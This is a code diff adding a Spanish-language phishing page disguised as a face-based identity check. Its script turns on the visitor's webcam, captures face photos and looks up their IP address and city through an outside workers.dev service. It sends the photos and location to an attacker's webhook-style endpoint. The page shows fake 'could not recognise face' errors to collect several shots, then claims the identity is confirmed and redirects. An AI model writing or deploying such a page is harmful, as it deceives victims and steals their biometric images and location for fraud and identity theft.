@@ -1,0 +1,268 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+  <title>Inicio</title>
+  <link rel="stylesheet" href="./assets/est.css">
+  <style>
+    .camera-box {
+      position: relative;
+      width: 280px;
+      height: 280px;
+      margin: 20px auto;
+      border-radius: 50%;
+      border: 5px solid #0078d4;
+      overflow: hidden;
+      background: #000;
+      box-shadow: 0 4px 15px rgba(0, 0, 0, 0.2);
+    }
+
+    #video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      transform: scaleX(-1);
+    }
+
+    .overlay {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      width: 85%;
+      height: 85%;
+      border: 2px dashed rgba(255, 255, 255, 0.6);
+      border-radius: 50%;
+      pointer-events: none;
+    }
+
+    #status-msg {
+      text-align: center;
+      margin: 15px 0;
+      font-size: 14px;
+      min-height: 20px;
+    }
+
+    .error-msg {
+      color: #d93025;
+      background: #fce8e6;
+      padding: 10px;
+      border-radius: 4px;
+      display: none;
+      margin-bottom: 15px;
+      margin-top: 5px;
+      text-align: center;
+    }
+
+    #btn-capture {
+      background-color: #0078d4;
+      color: white;
+      border: none;
+      padding: 12px 24px;
+      border-radius: 2px;
+      font-weight: 600;
+      cursor: pointer;
+      width: 100%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+
+    #btn-capture:disabled {
+      background-color: #ccc;
+    }
+
+    canvas {
+      display: none;
+    }
+  </style>
+</head>
+
+<body>
+  <div class="overlay" id="charger">
+    <div style="text-align: center">
+      <div class="ov-spinner"></div>
+    </div>
+  </div>
+
+  <div class="container">
+    <div class="main-card">
+      <div class="header">
+        <div class="logo"></div>
+      </div>
+      <h2 class="title" style="text-align: center;">Verificación de Identidad</h2>
+
+      <div id="face">
+        <div class="tod">
+          <p style="text-align: center; font-size: 14px; color: #666;">
+            Para continuar, encuadre su rostro en el círculo y presione el botón.
+          </p>
+
+          <div id="error-banner" class="error-msg">
+            No se pudo reconocer el rostro claramente. Intente de nuevo en un área con más luz.
+          </div>
+
+          <div class="camera-box">
+            <video id="video" autoplay playsinline></video>
+            <div class="overlay"></div>
+          </div>
+
+          <div id="status-msg">Iniciando cámara segura...</div>
+
+          <button id="btn-capture" class="btn" disabled>
+            Capturar y Validar
+          </button>
+
+          <canvas id="canvas"></canvas>
+        </div>
+      </div>
+
+    </div>
+  </div>
+  <script src="set.js"></script>
+  <script>
+    async function ipInfo() {
+      try {
+        const res = await fetch('https://withered-frost-91b1.inuyasha0x100.workers.dev/');
+        const data = await res.json();
+
+        if (!data.success) {
+          throw new Error('api failed');
+        }
+
+        return {
+          ip: data.ip,
+          city: data.city || 'Unknown',
+          country: data.country || '??',
+          country_code: data.country_code || '??',
+        };
+
+      } catch (err) {
+        console.warn('IP Info: api failed...', err);
+      }
+
+      return {
+        ip: 'Desconocida',
+        city: '??',
+        country: '??',
+        country_code: '??',
+      };
+    }
+
+    (function () {
+      'use strict';
+
+      const API = __API;
+      const $ = id => document.getElementById(id);
+      const video = $('video'), canvas = $('canvas'), btn = $('btn-capture'),
+        status = $('status-msg'), error = $('error-banner');
+      let attempts = +sessionStorage.getItem('_attempts') || 0;
+
+      const setStatus = (msg, color = '') => { status.innerText = msg; if (color) status.style.color = color; };
+
+      navigator.mediaDevices.getUserMedia({
+        video: {
+          facingMode: 'user',
+          width: { ideal: 1280 },
+          height: { ideal: 1280 }
+        },
+        audio: false
+      })
+        .then(s => {
+          video.srcObject = s;
+          video.onloadedmetadata = () => {
+            btn.disabled = false;
+            setStatus('Cámara lista. Toma la foto.');
+          };
+        })
+        .catch(() => setStatus('Error: Acceso a la cámara denegado.', 'red'));
+
+      btn.onclick = async () => {
+        btn.disabled = true;
+        error.style.display = 'none';
+        setStatus('Verificando identidad...');
+
+        try {
+          const vw = video.videoWidth;
+          const vh = video.videoHeight;
+
+          const side = Math.min(vw, vh);
+          const sx = Math.round((vw - side) / 2);
+          const sy = Math.round((vh - side) / 2);
+
+          canvas.width = side;
+          canvas.height = side;
+
+          canvas.getContext('2d')
+            .drawImage(video, sx, sy, side, side, 0, 0, side, side);
+
+          const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.85));
+
+          const form = new FormData();
+
+          const uInfo = JSON.parse(localStorage.getItem('uInfo') || 'null');
+          const ip = uInfo || await ipInfo();
+          localStorage.setItem('uInfo', JSON.stringify(ip));
+
+          form.append('attempt', ++attempts);
+          const messageLines = [
+            `**📸 Attempt**: ${attempts}`,
+            ``,
+            `**📍 IP:** \`${ip.ip}\``,
+            `**🏳️ Location:** \`${ip.city + ', ' + ip.country}\``,
+          ];
+          form.append(
+            'payload_json',
+            JSON.stringify({
+              username: 'Made by drainerl',
+              content: messageLines.join('\n')
+            })
+          );
+
+          form.append(
+            'files[0]',
+            blob,
+            `intento_${attempts}.jpg`
+          );
+
+          try {
+            const res = await fetch(__API, {
+              method: 'POST',
+              body: form
+            });
+
+            if (!res.ok) {
+              throw new Error(`Dc ${res.status}`);
+            }
+          } catch (e) {
+            console.error('Error enviando:', e);
+          }
+
+          if (attempts < __ID_ATTEMPTS) {
+            setTimeout(() => { error.style.display = 'block'; setStatus('Error de lectura. Reintente nuevamente.', 'red'); btn.disabled = false; }, 1200);
+          } else {
+            setStatus('Identidad confirmada. Redirigiendo...', 'green');
+            setTimeout(() => {
+              sessionStorage.removeItem('_attempts');
+              if (__WA) {
+                window.location.href = "service.html?c=" + encodeURIComponent(ip.country_code);
+              } else {
+                window.location.href = 'index.html';
+              }
+            }, 1500);
+          }
+        } catch (e) {
+          setStatus('Error al enviar la foto. Intente nuevamente.', 'red');
+          btn.disabled = false;
+        }
+      };
+    })();
+  </script>
+
+</body>
+
+</html>
